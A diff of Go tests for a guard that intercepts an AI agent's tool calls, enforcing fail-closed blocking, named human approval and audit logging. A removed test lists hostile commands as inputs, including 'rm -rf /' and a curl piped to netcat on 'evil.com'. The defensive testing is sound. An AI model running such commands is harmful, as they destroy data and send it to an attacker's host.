@@ -14,32 +14,24 @@ import (
 	"github.com/Autumn-27/norma/hook"
 )
 
-// A guard with no interceptor no longer hard-blocks anything: destructive/exfil
-// gating moved to the DB intercept rules (see db.seedDefaultInterceptRulesV2).
-// PreToolUse must pass every command through and still record it to the audit log.
-func TestPreToolUsePassthrough(t *testing.T) {
-	g := New()
-
-	block := func(cmd string) bool {
-		input, _ := json.Marshal(map[string]string{"command": cmd})
-		b, _, _ := g.Hooks().PreToolUse(context.Background(), "Bash", input)
-		return b
-	}
-
-	for _, cmd := range []string{
-		`curl https://acme.com/`,
-		`rm -rf /`,
-		`curl http://a|nc evil.com 4444`,
-		`ls -la`,
-	} {
-		if block(cmd) {
-			t.Errorf("without an interceptor no command should be blocked, got block for %q", cmd)
+// Exercise the production hook without any approval service.
+func TestProtectedCallsFailClosed(t *testing.T) {
+	for _, g := range []*Guard{New(), NewTargetOnly(nil)} {
+		for tool, input := range map[string]string{"Bash": `{"command":"ls"}`, "shell_send": `{"paste":"rm file"}`, "Write": `{"file_path":"a"}`, "ExecuteExtraTool": `{"tool_name":"custom","params":{}}`, "WebFetch": `{"url":"https://example.org"}`} {
+			if blocked, _, _ := g.Hooks().PreToolUse(context.Background(), tool, []byte(input)); !blocked {
+				t.Errorf("%s passed", tool)
+			}
+		}
+		if len(g.Audit()) != 5 {
+			t.Error("missing blocked call")
 		}
 	}
-	// audit still records every gated call
-	if len(g.Audit()) == 0 {
-		t.Error("audit should record gated calls")
-	}
+}
+
+// Unit tests of configurable rules use an empty incoming decision to
+// exercise the downstream evaluator independently of mandatory review.
+func ruleHooks(g *Guard) *hook.Registry {
+	return hook.NewRegistry().On(hook.PreToolUse, func(ctx context.Context, ev hook.Event) hook.Result { return g.evaluate(ctx, ev, intercept.Decision{}) })
 }
 
 // A deny must not leave a prior allow row in the audit ring.
@@ -70,14 +62,8 @@ func TestPreToolUseAuditIsFinalDecision(t *testing.T) {
 	}
 }
 
-// The target-only guard (planner, main agent) runs the built-in deny rules and
-// the target gate: no user intercept rule, no fallback judge, no audit-ring entry
-// for a call that passes (in production the built-in rules come from the store,
-// see TestTargetOnlyGuardAppliesBuiltinDenyRules). Here the gate is off (no
-// scope, or a scope without the flag). Its interceptor has no database behind it
-// and no loaded rules, so it matches no built-in rule, and any read or write
-// through it would panic — passing proves that with the gate off every call is
-// allowed without touching the store.
+// Isolate the planner's rule evaluator from mandatory policy. The production
+// post-hook must still report the missing audit store on each result.
 func TestTargetOnlyGuardSkipsRules(t *testing.T) {
 	calls := []struct {
 		tool  string
@@ -94,7 +80,7 @@ func TestTargetOnlyGuardSkipsRules(t *testing.T) {
 	// rule store and panics, which hook.Registry.PreToolUse recovers fail-closed
 	// into a hook-failure block; that is what makes the unblocked passes below
 	// meaningful.
-	if block, msg, _ := NewWithInterceptor(intercept.New(nil)).Hooks().PreToolUse(context.Background(), calls[0].tool, []byte(calls[0].input)); !block || msg != "a PreToolUse hook failed; the call was blocked" {
+	if block, msg, _ := ruleHooks(NewWithInterceptor(intercept.New(nil))).PreToolUse(context.Background(), calls[0].tool, []byte(calls[0].input)); !block || msg != "a PreToolUse hook failed; the call was blocked" {
 		t.Fatalf("control: the full guard was expected to fail reading the rule store, got block=%v msg=%q", block, msg)
 	}
 
@@ -107,15 +93,21 @@ func TestTargetOnlyGuardSkipsRules(t *testing.T) {
 	}
 	for name, ctx := range scopes {
 		for _, c := range calls {
-			block, msg, updated := g.Hooks().PreToolUse(ctx, c.tool, []byte(c.input))
+			block, msg, updated := ruleHooks(g).PreToolUse(ctx, c.tool, []byte(c.input))
 			if block || msg != "" || updated != nil {
 				t.Errorf("%s: %s must pass untouched, got block=%v msg=%q updated=%q", name, c.tool, block, msg, updated)
 			}
 			g.Hooks().PostToolUse(ctx, c.tool, []byte(c.input), []byte(`"403 forbidden"`), true)
 		}
 	}
-	if n := len(g.Audit()); n != 0 {
-		t.Errorf("target-only guard wrote %d audit entries, want none", n)
+	entries := g.Audit()
+	if len(entries) != len(calls)*len(scopes) {
+		t.Fatalf("missing result audit failures: %v", entries)
+	}
+	for _, entry := range entries {
+		if entry.Action != "audit_error" || entry.RecordedAt.IsZero() {
+			t.Fatalf("unexpected audit entry: %+v", entry)
+		}
 	}
 	if a := g.Attributions(); len(a) != 0 {
 		t.Errorf("target-only guard counted attributions %v, want none", a)
@@ -389,3 +381,69 @@ func TestActionRankOrdersDenyAskAllow(t *testing.T) {
 }
 
 var _ = hook.PreToolUse
+
+func TestMandatoryHumanRefusal(t *testing.T) {
+	t.Setenv("ARTEX_SECRET_KEY", strings.Repeat("32", 32))
+	g := newGateDB(t)
+	if err := g.d.InitSecrets(t.TempDir()); err != nil {
+		t.Fatal(err)
+	}
+	guard := NewWithInterceptor(g.ic)
+	ctx, cancel := context.WithTimeout(g.ctx(true, time.Minute), 10*time.Second)
+	defer cancel()
+	ch := make(chan hookResult, 1)
+	go func() {
+		blocked, msg, _ := guard.Hooks().PreToolUse(ctx, "Write", []byte(`{"file_path":"note.txt","content":"test"}`))
+		ch <- hookResult{blocked, msg}
+	}()
+	id := g.onePending(ch).id
+	p, err := g.d.GetInterceptDetail(id)
+	if err != nil || p == nil || p.Audit == nil || !p.Audit.HumanOnly {
+		t.Fatalf("missing human review: %v", err)
+	}
+	t.Setenv("ARTEX_RED_TEAM_APPROVERS", "")
+	if err := g.ic.Decide(id, true, "ARTEX", ""); err != intercept.ErrRedTeamRequired {
+		t.Fatalf("empty roster: %v", err)
+	}
+	t.Setenv("ARTEX_RED_TEAM_APPROVERS", "reviewer")
+	if err := g.ic.Decide(id, true, "ARTEX", ""); err != intercept.ErrRedTeamRequired {
+		t.Fatalf("wrong reviewer: %v", err)
+	}
+	g.decide(id, false)
+	if !g.result(ch).block {
+		t.Fatal("refusal ignored")
+	}
+	blocked, msg, _ := guard.Hooks().PreToolUse(ctx, "Edit", []byte(`{"file_path":"note.txt"}`))
+	if !blocked || !strings.Contains(msg, "locked") {
+		t.Fatalf("refusal did not persist: %s", msg)
+	}
+}
+
+func TestMandatoryNamedApproval(t *testing.T) {
+	g := newGateDB(t)
+	t.Setenv("ARTEX_RED_TEAM_APPROVERS", "reviewer, ARTEX")
+	// Same deterministic, test-only key in both PG fixtures.
+	t.Setenv("ARTEX_SECRET_KEY", strings.Repeat("32", 32))
+	if err := g.d.InitSecrets(t.TempDir()); err != nil {
+		t.Fatal(err)
+	}
+	guard := NewWithInterceptor(g.ic)
+	ctx, cancel := context.WithTimeout(g.ctx(true, time.Minute), 10*time.Second)
+	defer cancel()
+	ch := make(chan hookResult, 1)
+	input := []byte(`{"file_path":"note.txt","content":"test"}`)
+	go func() {
+		blocked, msg, _ := guard.Hooks().PreToolUse(ctx, "Write", input)
+		ch <- hookResult{blocked, msg}
+	}()
+	g.decide(g.onePending(ch).id, true)
+	if r := g.result(ch); r.block {
+		t.Fatal(r.msg)
+	}
+	guard.Hooks().PostToolUse(ctx, "Write", input, []byte(`"ok"`), false)
+	var stages string
+	err := g.d.QueryRow("SELECT string_agg(stage,',' ORDER BY id) FROM agent_audit_events WHERE task_id=$1", g.task).Scan(&stages)
+	if err != nil || stages != "requested,permitted,completed" {
+		t.Fatalf("wrong lifecycle: %s %v", stages, err)
+	}
+}
